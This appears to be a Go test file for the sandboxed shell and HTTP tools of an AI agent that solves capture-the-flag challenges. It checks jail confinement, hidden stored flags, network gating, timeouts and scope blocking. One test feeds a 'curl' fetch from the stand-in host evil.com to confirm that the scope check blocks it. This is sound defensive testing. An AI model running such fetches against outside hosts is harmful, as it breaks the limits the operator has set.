@@ -1,0 +1,180 @@
+package tools
+
+import (
+	"context"
+	"encoding/json"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"osm/internal/scope"
+)
+
+func newTools(t *testing.T, net bool) *Tools {
+	t.Helper()
+	if !JailWorks() {
+		t.Skip("bubblewrap not usable here")
+	}
+	sc, _ := scope.Parse("127.0.0.0/8,::1,localhost")
+	dir := t.TempDir()
+	os.WriteFile(filepath.Join(dir, "cipher.txt"), []byte("T1NNe2luX3RoZV9ib3h9\n"), 0o644)
+	return &Tools{Box: Box{Dir: dir, Home: t.TempDir(), Net: net, Timeout: 10 * time.Second}, Scope: sc}
+}
+
+func call(t *Tools, name string, args map[string]string) Result {
+	b, _ := json.Marshal(args)
+	return t.Call(context.Background(), name, string(b))
+}
+
+func TestSchemasAreTheTrainedOnes(t *testing.T) {
+	var s []struct {
+		Function struct{ Name, Description string } `json:"function"`
+	}
+	if err := json.Unmarshal(Schemas, &s); err != nil {
+		t.Fatal(err)
+	}
+	if len(s) != 2 || s[0].Function.Name != "run_shell" || s[1].Function.Name != "http_request" { // no RAG for now: search_kb dropped
+		t.Fatalf("tool set: %+v", s)
+	}
+	if s[0].Function.Description != "Run a bash command in the challenge box (working dir /chal) and return its output" {
+		t.Fatalf("description reworded: %q", s[0].Function.Description)
+	}
+	if !strings.HasPrefix(string(Schemas), `[{"type": "function", "function": {"name": "run_shell", "description"`) {
+		t.Fatalf("key order/spacing differs from osm/agent_tools.py: %.80s", Schemas)
+	}
+}
+
+func TestShellRunsInTheChallengeDir(t *testing.T) {
+	tl := newTools(t, false)
+	r := call(tl, "run_shell", map[string]string{"command": "base64 -d cipher.txt"})
+	if r.Out != "OSM{in_the_box}" || !r.Ran || r.Input != "base64 -d cipher.txt" {
+		t.Fatalf("got %+v", r)
+	}
+}
+
+func TestJailWritesOnlyInItsDir(t *testing.T) {
+	tl := newTools(t, false)
+	if r := call(tl, "run_shell", map[string]string{"command": "echo hi > new.txt && cat new.txt"}); r.Out != "hi" {
+		t.Fatalf("write in dir: %+v", r)
+	}
+	home, _ := os.UserHomeDir()
+	victim := filepath.Join(home, ".osm_jail_test_should_not_exist")
+	r := call(tl, "run_shell", map[string]string{"command": "touch " + victim})
+	if _, err := os.Stat(victim); err == nil {
+		os.Remove(victim)
+		t.Fatalf("jail let a write through outside its dir: %+v", r)
+	}
+}
+
+func TestHiddenPathsAreNotReadable(t *testing.T) {
+	// stored solves (run records, the flag memory file) must not be readable as "evidence"
+	tl := newTools(t, false)
+	runs := t.TempDir()
+	os.WriteFile(filepath.Join(runs, "state.json"), []byte("OSM{old_solve}"), 0o600)
+	flags := filepath.Join(t.TempDir(), "flags.json")
+	os.WriteFile(flags, []byte("OSM{remembered}"), 0o600)
+	work := filepath.Join(runs, "work") // a web task's scratch dir lives inside the run folder
+	os.Mkdir(work, 0o700)
+	tl.Box.Dir, tl.Box.Hide = work, []string{runs, flags, filepath.Join(runs, "missing")}
+	r := call(tl, "run_shell", map[string]string{"command": "cat ../state.json " + flags + "; echo ok > here.txt && cat here.txt"})
+	if strings.Contains(r.Out, "OSM{") || !strings.HasSuffix(r.Out, "ok") {
+		t.Fatalf("hidden paths leaked or the dir broke: %q", r.Out)
+	}
+}
+
+func TestNoNetworkUnlessAsked(t *testing.T) {
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) { w.Write([]byte("reached")) }))
+	defer srv.Close()
+	tl := newTools(t, false)
+	if r := call(tl, "run_shell", map[string]string{"command": "curl -s -m 3 " + srv.URL}); strings.Contains(r.Out, "reached") {
+		t.Fatalf("jail without Net reached the host: %q", r.Out)
+	}
+	tl.Box.Net = true
+	if r := call(tl, "run_shell", map[string]string{"command": "curl -s -m 3 " + srv.URL}); r.Out != "reached" {
+		t.Fatalf("jail with Net can't reach the host's loopback: %q", r.Out)
+	}
+}
+
+func TestEmptyOutputShowsExitCode(t *testing.T) {
+	tl := newTools(t, false)
+	if r := call(tl, "run_shell", map[string]string{"command": "false"}); r.Out != "(exit code 1, no output)" {
+		t.Fatalf("got %q", r.Out)
+	}
+}
+
+func TestLongOutputIsTruncated(t *testing.T) {
+	tl := newTools(t, false)
+	r := call(tl, "run_shell", map[string]string{"command": "head -c 5000 /dev/zero | tr '\\0' a"})
+	if !strings.HasSuffix(r.Out, "\n... [2000 more chars truncated]") || !strings.HasPrefix(r.Out, strings.Repeat("a", MaxOut)) {
+		t.Fatalf("got %d chars: %q", len(r.Out), r.Out[len(r.Out)-40:])
+	}
+}
+
+func TestTimeoutKillsThePipeline(t *testing.T) {
+	tl := newTools(t, false)
+	tl.Box.Timeout = time.Second
+	t0 := time.Now()
+	r := call(tl, "run_shell", map[string]string{"command": "echo started; sleep 30 | cat"})
+	if time.Since(t0) > 5*time.Second || !strings.Contains(r.Out, "timed out after 1s") || !strings.HasPrefix(r.Out, "started") {
+		t.Fatalf("took %v, got %q", time.Since(t0), r.Out)
+	}
+}
+
+func TestScopeBlocksBeforeRunning(t *testing.T) {
+	tl := newTools(t, false)
+	r := call(tl, "run_shell", map[string]string{"command": "curl -s evil.com > fetched.txt"})
+	if r.Ran || r.Blocked == "" || !strings.HasPrefix(r.Out, "(not run: blocked by scope") {
+		t.Fatalf("got %+v", r)
+	}
+	if _, err := os.Stat(filepath.Join(tl.Box.Dir, "fetched.txt")); err == nil {
+		t.Fatal("command ran despite the block")
+	}
+	if r := call(tl, "http_request", map[string]string{"method": "GET", "url": "http://10.0.0.1/", "body": ""}); r.Ran || r.Blocked == "" {
+		t.Fatalf("http_request out of scope: %+v", r)
+	}
+}
+
+func TestHTTPRequest(t *testing.T) {
+	var gotBody string
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		b, _ := io.ReadAll(r.Body)
+		gotBody = r.Method + " " + string(b)
+		w.Header().Set("X-Clue", "yes")
+		w.WriteHeader(403)
+		w.Write([]byte("forbidden page"))
+	}))
+	defer srv.Close()
+	tl := newTools(t, true)
+	r := call(tl, "http_request", map[string]string{"method": "post", "url": srv.URL + "/login", "body": "user=admin"})
+	if !r.Ran || !strings.HasPrefix(r.Out, "HTTP/1.1 403") || !strings.Contains(r.Out, "X-Clue: yes") || !strings.HasSuffix(r.Out, "forbidden page") {
+		t.Fatalf("got %+v", r)
+	}
+	if gotBody != "POST user=admin" {
+		t.Fatalf("server saw %q", gotBody)
+	}
+}
+
+func TestBadCalls(t *testing.T) {
+	tl := newTools(t, false)
+	if r := tl.Call(context.Background(), "nmap_scan", `{}`); r.Out != "unknown tool 'nmap_scan'; available: run_shell, http_request" {
+		t.Fatalf("unknown tool: %q", r.Out)
+	}
+	if r := tl.Call(context.Background(), "run_shell", `["ls"]`); r.Out != "arguments must be a JSON object" || r.Ran {
+		t.Fatalf("bad args: %+v", r)
+	}
+}
+
+func TestTextCalls(t *testing.T) {
+	cs := TextCalls("x <tool_call>\n{\"name\": \"run_shell\", \"arguments\": {\"command\": \"ls\"}}\n</tool_call>" +
+		"<tool_call><function=http_request>\n<parameter=url>\nhttp://127.0.0.1:8000/\n</parameter>\n</function></tool_call>" +
+		"<tool_call>{broken</tool_call>")
+	if len(cs) != 3 || cs[0].Name != "run_shell" || cs[0].Args != `{"command":"ls"}` ||
+		cs[1].Name != "http_request" || cs[1].Args != `{"url":"http://127.0.0.1:8000/"}` || cs[2].Err == "" {
+		t.Fatalf("got %+v", cs)
+	}
+}
